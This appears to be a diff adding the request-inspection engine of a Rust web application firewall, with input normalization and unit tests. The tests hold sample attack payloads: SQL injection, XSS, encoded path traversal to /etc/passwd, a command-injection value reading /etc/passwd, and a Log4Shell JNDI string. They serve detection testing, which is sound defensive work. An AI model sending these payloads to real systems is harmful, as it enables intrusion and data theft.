@@ -1,0 +1,591 @@
+use std::collections::HashSet;
+use std::path::Path;
+
+use crate::config::CrsConfig;
+use crate::event::Severity;
+use crate::http::HttpRequest;
+use crate::rules::RuleSet;
+
+const DEFAULT_THRESHOLD: i32 = 5;
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct RuleMatch {
+    pub rule_id: u32,
+    pub message: String,
+    pub severity: Severity,
+    pub score: i32,
+    // "REQUEST_URI", "ARGS", "REQUEST_HEADERS", "REQUEST_BODY", "REQUEST_METHOD",
+    // "REQUEST_LINE", or "ARGS:<name>" / "REQUEST_HEADERS:<name>" with a selector.
+    pub target: String,
+}
+
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Verdict {
+    pub matches: Vec<RuleMatch>,
+    pub score: i32,
+    pub threshold: i32,
+    pub attack: bool, // score >= threshold
+}
+
+#[derive(Clone, Debug)]
+pub(crate) struct Target {
+    pub(crate) label: &'static str,
+    pub(crate) name: Option<String>,
+    pub(crate) raw: String,
+    #[allow(dead_code)]
+    pub(crate) normalized: String,
+}
+
+pub struct WebEngine {
+    rules: RuleSet,
+    shadow: Option<RuleSet>,
+    threshold: i32,
+    paranoia_level: u8,
+}
+
+impl WebEngine {
+    pub fn new() -> Self {
+        Self::with_threshold(DEFAULT_THRESHOLD)
+    }
+
+    pub fn with_threshold(threshold: i32) -> Self {
+        WebEngine {
+            rules: RuleSet::builtin(),
+            shadow: None,
+            threshold,
+            paranoia_level: 1,
+        }
+    }
+
+    /// Build from config: empty rule_pack => builtin pack; otherwise load a
+    /// .conf file or directory. Non-empty shadow_pack loads a second RuleSet
+    /// reported only via `inspect_shadow`. Err only when an explicitly
+    /// configured path cannot be read/loaded; bad individual rules are skipped.
+    pub fn from_config(cfg: &CrsConfig) -> Result<Self, String> {
+        let paranoia_level = cfg.paranoia_level.clamp(1, 4);
+        let threshold = cfg.inbound_threshold;
+
+        let rules = if cfg.rule_pack.trim().is_empty() {
+            RuleSet::builtin()
+        } else {
+            let (rs, stats) = RuleSet::load_path(Path::new(&cfg.rule_pack), paranoia_level)?;
+            if stats.skipped > 0 {
+                eprintln!(
+                    "phylax: rule_pack loaded {} rules, skipped {}",
+                    stats.loaded, stats.skipped
+                );
+            }
+            rs
+        };
+
+        let shadow = if cfg.shadow_pack.trim().is_empty() {
+            None
+        } else {
+            let (rs, stats) = RuleSet::load_path(Path::new(&cfg.shadow_pack), paranoia_level)?;
+            if stats.skipped > 0 {
+                eprintln!(
+                    "phylax: shadow_pack loaded {} rules, skipped {}",
+                    stats.loaded, stats.skipped
+                );
+            }
+            Some(rs)
+        };
+
+        Ok(WebEngine {
+            rules,
+            shadow,
+            threshold,
+            paranoia_level,
+        })
+    }
+
+    pub fn inspect(&self, req: &HttpRequest) -> Verdict {
+        let matches = self.rules.inspect(req);
+        let score: i32 = matches.iter().map(|m| m.score).sum();
+        Verdict {
+            matches,
+            score,
+            threshold: self.threshold,
+            attack: score >= self.threshold,
+        }
+    }
+
+    pub fn inspect_shadow(&self, req: &HttpRequest) -> Vec<RuleMatch> {
+        self.shadow
+            .as_ref()
+            .map(|s| s.inspect(req))
+            .unwrap_or_default()
+    }
+
+    pub fn paranoia_level(&self) -> u8 {
+        self.paranoia_level
+    }
+
+    pub fn rule_count(&self) -> usize {
+        self.rules.len()
+    }
+}
+
+pub(crate) fn build_targets(req: &HttpRequest) -> Vec<Target> {
+    let mut out = Vec::new();
+    let mut seen = HashSet::new();
+
+    push_target(&mut out, &mut seen, "REQUEST_URI", None, req.uri.clone());
+    push_target(
+        &mut out,
+        &mut seen,
+        "REQUEST_METHOD",
+        None,
+        req.method.clone(),
+    );
+    let request_line = format!("{} {} {}", req.method, req.uri, req.version);
+    push_target(&mut out, &mut seen, "REQUEST_LINE", None, request_line);
+
+    let query = req.query.strip_prefix('?').unwrap_or(req.query.as_str());
+    for pair in query.split('&').filter(|p| !p.is_empty()) {
+        let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
+        let key = url_decode(k);
+        // Key targets carry no param name so ARGS:<name> selectors only hit values.
+        push_target(&mut out, &mut seen, "ARGS", None, key.clone());
+        push_target(&mut out, &mut seen, "ARGS", Some(key), url_decode(v));
+    }
+
+    let mut form_body = false;
+    for (name, value) in &req.headers {
+        push_target(
+            &mut out,
+            &mut seen,
+            "REQUEST_HEADERS",
+            Some(name.clone()),
+            value.clone(),
+        );
+        if name.eq_ignore_ascii_case("content-type")
+            && value.to_ascii_lowercase().contains("application/x-www-form-urlencoded")
+        {
+            form_body = true;
+        }
+    }
+
+    if !req.body.is_empty() {
+        let body = String::from_utf8_lossy(&req.body).into_owned();
+        push_target(&mut out, &mut seen, "REQUEST_BODY", None, body.clone());
+        if form_body {
+            for pair in body.split('&').filter(|p| !p.is_empty()) {
+                let (k, v) = pair.split_once('=').unwrap_or((pair, ""));
+                let key = url_decode(k);
+                push_target(&mut out, &mut seen, "ARGS", Some(key), url_decode(v));
+            }
+        }
+    }
+
+    out
+}
+
+fn push_target(
+    out: &mut Vec<Target>,
+    seen: &mut HashSet<(&'static str, Option<String>, String)>,
+    label: &'static str,
+    name: Option<String>,
+    raw: String,
+) {
+    if raw.is_empty() || !seen.insert((label, name.clone(), raw.clone())) {
+        return;
+    }
+    let normalized = normalize(&raw);
+    out.push(Target {
+        label,
+        name,
+        raw,
+        normalized,
+    });
+}
+
+fn normalize(input: &str) -> String {
+    let decoded = url_decode(&url_decode(input));
+    let entities = html_entity_decode(&decoded);
+    let no_nulls = remove_nulls(&entities);
+    let lower = no_nulls.to_lowercase();
+    compress_whitespace(&lower)
+}
+
+pub(crate) fn hex_val(b: u8) -> Option<u8> {
+    match b {
+        b'0'..=b'9' => Some(b - b'0'),
+        b'a'..=b'f' => Some(b - b'a' + 10),
+        b'A'..=b'F' => Some(b - b'A' + 10),
+        _ => None,
+    }
+}
+
+pub(crate) fn url_decode(input: &str) -> String {
+    let bytes = input.as_bytes();
+    let mut out = Vec::with_capacity(bytes.len());
+    let mut i = 0;
+    while i < bytes.len() {
+        match bytes[i] {
+            b'%' if i + 2 < bytes.len() => {
+                if let (Some(h), Some(l)) = (hex_val(bytes[i + 1]), hex_val(bytes[i + 2])) {
+                    out.push((h << 4) | l);
+                    i += 3;
+                } else {
+                    out.push(b'%');
+                    i += 1;
+                }
+            }
+            b'+' => {
+                out.push(b' ');
+                i += 1;
+            }
+            b => {
+                out.push(b);
+                i += 1;
+            }
+        }
+    }
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+pub(crate) fn html_entity_decode(input: &str) -> String {
+    let mut out = String::with_capacity(input.len());
+    let mut rest = input;
+    while let Some(amp) = rest.find('&') {
+        out.push_str(&rest[..amp]);
+        let after = &rest[amp + 1..];
+        if let Some(semi) = after.find(';') {
+            let entity = &after[..semi];
+            let decoded = match entity {
+                "lt" => Some('<'),
+                "gt" => Some('>'),
+                "amp" => Some('&'),
+                "quot" => Some('"'),
+                "apos" => Some('\''),
+                _ => decode_numeric_entity(entity),
+            };
+            if let Some(c) = decoded {
+                out.push(c);
+                rest = &after[semi + 1..];
+                continue;
+            }
+        }
+        out.push('&');
+        rest = after;
+    }
+    out.push_str(rest);
+    out
+}
+
+fn decode_numeric_entity(entity: &str) -> Option<char> {
+    let num = entity.strip_prefix('#')?;
+    let value = if let Some(hex) = num.strip_prefix('x').or_else(|| num.strip_prefix('X')) {
+        u32::from_str_radix(hex, 16).ok()?
+    } else {
+        num.parse::<u32>().ok()?
+    };
+    if value <= 0x7f {
+        char::from_u32(value)
+    } else {
+        None
+    }
+}
+
+pub(crate) fn remove_nulls(input: &str) -> String {
+    input.chars().filter(|&c| c != '\0').collect()
+}
+
+pub(crate) fn compress_whitespace(input: &str) -> String {
+    let mut out = String::with_capacity(input.len());
+    let mut pending_space = false;
+    for c in input.chars() {
+        if c.is_ascii_whitespace() {
+            pending_space = !out.is_empty();
+        } else {
+            if pending_space {
+                out.push(' ');
+                pending_space = false;
+            }
+            out.push(c);
+        }
+    }
+    out
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn get(uri: &str, query: &str) -> HttpRequest {
+        HttpRequest {
+            method: "GET".to_string(),
+            uri: uri.to_string(),
+            path: uri.split('?').next().unwrap_or(uri).to_string(),
+            query: query.to_string(),
+            version: "HTTP/1.1".to_string(),
+            headers: vec![("Host".to_string(), "example.com".to_string())],
+            body: Vec::new(),
+            body_truncated: false,
+        }
+    }
+
+    fn has_rule(v: &Verdict, id: u32) -> bool {
+        v.matches.iter().any(|m| m.rule_id == id)
+    }
+
+    fn temp_conf(name: &str, content: &str) -> std::path::PathBuf {
+        let dir = std::env::temp_dir().join(format!(
+            "phylax-engine-{}-{}",
+            std::process::id(),
+            name
+        ));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.join("rules.conf");
+        std::fs::write(&path, content).unwrap();
+        path
+    }
+
+    #[test]
+    fn url_decode_handles_hex_plus_and_invalid() {
+        assert_eq!(url_decode("%2e%2e%2f"), "../");
+        assert_eq!(url_decode("a+b"), "a b");
+        assert_eq!(url_decode("100%"), "100%");
+        assert_eq!(url_decode("%zz"), "%zz");
+        assert_eq!(url_decode(&url_decode("%252e%252e%252f")), "../");
+    }
+
+    #[test]
+    fn html_entities_decode_once() {
+        assert_eq!(html_entity_decode("&lt;script&gt;"), "<script>");
+        assert_eq!(
+            html_entity_decode("&quot;x&quot; &#39;y&#39; &apos;z&apos;"),
+            "\"x\" 'y' 'z'"
+        );
+        assert_eq!(html_entity_decode("&#60;&#x3e;"), "<>");
+        assert_eq!(html_entity_decode("&amp;lt;"), "&lt;");
+        assert_eq!(html_entity_decode("&#x2603;"), "&#x2603;");
+        assert_eq!(html_entity_decode("a & b"), "a & b");
+    }
+
+    #[test]
+    fn nulls_and_whitespace() {
+        assert_eq!(remove_nulls("a\0b\0"), "ab");
+        assert_eq!(compress_whitespace("  a \t\n b  "), "a b");
+        assert_eq!(compress_whitespace("\t\n"), "");
+    }
+
+    #[test]
+    fn normalize_double_decodes_and_entities() {
+        assert_eq!(normalize("  %253cSCRIPT%253e  "), "<script>");
+        assert_eq!(normalize("a%00b\t\tc"), "ab c");
+        assert_eq!(normalize("&lt;script&gt;"), "<script>");
+    }
+
+    #[test]
+    fn detects_sqli_in_query() {
+        let req = get("/item?id=1' OR '1'='1", "id=1' OR '1'='1");
+        let v = WebEngine::new().inspect(&req);
+        assert!(v.attack);
+        assert!(has_rule(&v, 942100));
+        assert!(v
+            .matches
+            .iter()
+            .any(|m| m.rule_id == 942100 && m.severity == Severity::Critical && m.target == "ARGS"));
+    }
+
+    #[test]
+    fn detects_xss_in_query() {
+        let req = get("/search?q=<script>alert(1)</script>", "q=<script>alert(1)</script>");
+        let v = WebEngine::new().inspect(&req);
+        assert!(v.attack);
+        assert!(has_rule(&v, 941100));
+    }
+
+    #[test]
+    fn detects_encoded_xss_after_normalization() {
+        let req = get(
+            "/search?q=%26lt%3Bscript%26gt%3Balert(1)%26lt%3B%2Fscript%26gt%3B",
+            "q=%26lt%3Bscript%26gt%3Balert(1)%26lt%3B%2Fscript%26gt%3B",
+        );
+        let v = WebEngine::new().inspect(&req);
+        assert!(v.attack);
+        assert!(has_rule(&v, 941100));
+    }
+
+    #[test]
+    fn detects_path_traversal() {
+        let req = get("/../../etc/passwd", "");
+        let v = WebEngine::new().inspect(&req);
+        assert!(v.attack);
+        assert!(has_rule(&v, 930100));
+
+        let encoded = get("/%252e%252e%252fetc%252fpasswd", "");
+        let v2 = WebEngine::new().inspect(&encoded);
+        assert!(v2.attack);
+        assert!(has_rule(&v2, 930100));
+    }
+
+    #[test]
+    fn detects_command_injection() {
+        let req = get("/ping?host=127.0.0.1;cat /etc/passwd", "host=127.0.0.1;cat /etc/passwd");
+        let v = WebEngine::new().inspect(&req);
+        assert!(v.attack);
+        assert!(has_rule(&v, 932100));
+    }
+
+    #[test]
+    fn detects_log4shell_in_header() {
+        let req = HttpRequest {
+            method: "GET".to_string(),
+            uri: "/".to_string(),
+            path: "/".to_string(),
+            query: String::new(),
+            version: "HTTP/1.1".to_string(),
+            headers: vec![("User-Agent".to_string(), "${jndi:ldap://x/a}".to_string())],
+            body: Vec::new(),
+            body_truncated: false,
+        };
+        let v = WebEngine::new().inspect(&req);
+        assert!(has_rule(&v, 944150));
+        assert!(v.attack);
+        let m = v.matches.iter().find(|m| m.rule_id == 944150).unwrap();
+        assert_eq!(m.severity, Severity::Critical);
+        assert!(m.score >= 4);
+        assert_eq!(m.target, "REQUEST_HEADERS");
+    }
+
+    #[test]
+    fn benign_request_is_clean() {
+        let req = HttpRequest {
+            method: "GET".to_string(),
+            uri: "/index.html?q=hello+world".to_string(),
+            path: "/index.html".to_string(),
+            query: "q=hello+world".to_string(),
+            version: "HTTP/1.1".to_string(),
+            headers: vec![
+                ("Host".to_string(), "example.com".to_string()),
+                ("User-Agent".to_string(), "Mozilla/5.0 (X11; Linux x86_64)".to_string()),
+                ("Accept".to_string(), "text/html,application/xhtml+xml".to_string()),
+            ],
+            body: b"ok".to_vec(),
+            body_truncated: false,
+        };
+        let v = WebEngine::new().inspect(&req);
+        assert!(!v.attack);
+        assert!(v.matches.is_empty(), "unexpected matches: {:?}", v.matches);
+    }
+
+    #[test]
+    fn detects_sqli_in_form_body() {
+        let req = HttpRequest {
+            method: "POST".to_string(),
+            uri: "/item".to_string(),
+            path: "/item".to_string(),
+            query: String::new(),
+            version: "HTTP/1.1".to_string(),
+            headers: vec![
+                ("Host".to_string(), "example.com".to_string()),
+                (
+                    "Content-Type".to_string(),
+                    "application/x-www-form-urlencoded".to_string(),
+                ),
+            ],
+            body: b"id=1' OR '1'='1".to_vec(),
+            body_truncated: false,
+        };
+        let v = WebEngine::new().inspect(&req);
+        assert!(v.attack);
+        assert!(v
+            .matches
+            .iter()
+            .any(|m| m.rule_id == 942100 && m.target == "REQUEST_BODY"));
+        assert!(v
+            .matches
+            .iter()
+            .any(|m| m.rule_id == 942100 && m.target == "ARGS"));
+    }
+
+    #[test]
+    fn new_engine_has_builtin_pack_defaults() {
+        let engine = WebEngine::new();
+        assert_eq!(engine.paranoia_level(), 1);
+        assert_eq!(engine.rule_count(), 9);
+        assert!(engine.inspect_shadow(&get("/", "")).is_empty());
+        assert_eq!(WebEngine::with_threshold(3).inspect(&get("/", "")).threshold, 3);
+    }
+
+    #[test]
+    fn from_config_empty_pack_uses_builtin() {
+        let cfg = CrsConfig::default();
+        let engine = WebEngine::from_config(&cfg).unwrap();
+        assert_eq!(engine.paranoia_level(), 1);
+        assert_eq!(engine.rule_count(), 9);
+        let req = get("/item?id=1' OR '1'='1", "id=1' OR '1'='1");
+        let v = engine.inspect(&req);
+        assert!(v.attack);
+        assert!(has_rule(&v, 942100));
+    }
+
+    #[test]
+    fn from_config_loads_conf_pack() {
+        let path = temp_conf(
+            "pack",
+            "SecRule ARGS \"@contains evil\" \"id:990001,msg:'custom evil',severity:'ERROR'\"\n",
+        );
+        let mut cfg = CrsConfig::default();
+        cfg.rule_pack = path.to_string_lossy().into_owned();
+        cfg.inbound_threshold = 4;
+        let engine = WebEngine::from_config(&cfg).unwrap();
+        assert_eq!(engine.rule_count(), 1);
+        let v = engine.inspect(&get("/?q=evil", "q=evil"));
+        assert!(v.attack);
+        assert_eq!(v.threshold, 4);
+        assert_eq!(v.score, 4);
+        assert_eq!(v.matches.len(), 1);
+        let m = &v.matches[0];
+        assert_eq!(m.rule_id, 990001);
+        assert_eq!(m.message, "custom evil");
+        assert_eq!(m.severity, Severity::High);
+        assert_eq!(m.target, "ARGS");
+        let clean = engine.inspect(&get("/index.html", ""));
+        assert!(!clean.attack);
+        assert!(clean.matches.is_empty());
+        let _ = std::fs::remove_dir_all(path.parent().unwrap());
+    }
+
+    #[test]
+    fn from_config_shadow_pack_only_reported_by_inspect_shadow() {
+        let path = temp_conf(
+            "shadow",
+            "SecRule ARGS \"@contains hello\" \"id:990002,msg:'shadow hit',severity:'WARNING'\"\n",
+        );
+        let mut cfg = CrsConfig::default();
+        cfg.shadow_pack = path.to_string_lossy().into_owned();
+        let engine = WebEngine::from_config(&cfg).unwrap();
+        assert_eq!(engine.rule_count(), 9);
+
+        let req = get("/?q=hello", "q=hello");
+        let v = engine.inspect(&req);
+        assert!(!v.attack);
+        assert!(v.matches.is_empty());
+        let shadow = engine.inspect_shadow(&req);
+        assert_eq!(shadow.len(), 1);
+        assert_eq!(shadow[0].rule_id, 990002);
+        assert_eq!(shadow[0].target, "ARGS");
+
+        let sql = get("/item?id=1' OR '1'='1", "id=1' OR '1'='1");
+        let v2 = engine.inspect(&sql);
+        assert!(v2.attack);
+        assert!(engine.inspect_shadow(&sql).is_empty());
+        let _ = std::fs::remove_dir_all(path.parent().unwrap());
+    }
+
+    #[test]
+    fn from_config_missing_packs_error() {
+        let mut cfg = CrsConfig::default();
+        cfg.rule_pack = "/definitely/not/here/phylax-pack.conf".to_string();
+        assert!(WebEngine::from_config(&cfg).is_err());
+
+        let mut cfg2 = CrsConfig::default();
+        cfg2.shadow_pack = "/definitely/not/here/phylax-shadow.conf".to_string();
+        assert!(WebEngine::from_config(&cfg2).is_err());
+    }
+}
